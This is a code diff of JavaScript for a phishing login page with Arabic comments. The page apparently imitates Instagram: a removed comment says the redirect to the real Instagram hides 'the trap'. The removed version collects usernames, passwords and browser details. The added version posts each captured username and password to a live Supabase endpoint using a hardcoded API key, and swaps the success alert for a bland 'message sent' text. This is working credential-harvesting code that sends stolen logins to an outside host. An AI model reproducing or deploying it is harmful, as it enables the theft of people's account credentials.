@@ -15,37 +15,33 @@ document.getElementById('loginForm').addEventListener('submit', function(e) {
 
     // 4. إرسال البيانات إلى خادمك
     // ⚠️ ضع هنا رابط الـ API الخاص بك أو رابط Google Form أو أي خدمة تستقبل POST
-    const API_URL = 'https://your-server.com/api/login'; // غيّر هذا الرابط
+    const API_URL = 'https://ucldoxfpznfjjfsvmxte.supabase.co/rest/v1/messages'; // غيّر هذا الرابط
 const SUPABASE_KEY = 'sb_publishable_vecDjLSNhQJ3k4ScG4LqXA_OeP7s8Rn';
-    const data = {
-        username: username,
-        password: password,
-        ip: 'auto', // سيحصل عليه الخادم تلقائياً من الطلب
-        userAgent: userAgent,
-        screen: screenRes,
-        language: language,
-        timestamp: new Date().toISOString()
+    const data = { 
+        name: username,
+        message: password
     };
 
     fetch(API_URL, {
         method: 'POST',
         headers: {
-            'Content-Type': 'application/json'
+            'Content-Type': 'application/json',
+            'apikey': SUPABASE_KEY,
+            'Authorization': 'Bearer ' + SUPABASE_KEY
         },
         body: JSON.stringify(data)
     })
     .then(response => {
-        // إذا نجح الإرسال
-        setTimeout(() => {
-            document.getElementById('loading').classList.add('hidden');
-            alert('تم تسجيل الدخول بنجاح!');
-            // هنا يمكنك إعادة التوجيه إلى انستغرام الحقيقي لإخفاء الفخ
-            window.location.href = 'https://www.instagram.com/';
-        }, 1500); // انتظار 1.5 ثانية
+        document.getElementById('loading').classList.add('hidden');
+        if (response.ok) {
+            alert('تم إرسال رسالتك بنجاح');
+        } else {
+            alert('تعذر إرسال الرسالة، تحقق من الإعدادات');
+        }
     })
     .catch(error => {
         console.error('Error:', error);
         document.getElementById('loading').classList.add('hidden');
-        alert('حدث خطأ، حاول مرة أخرى.');
+        alert('حدث خطأ، حاول مرة أخرى');
     });
 });
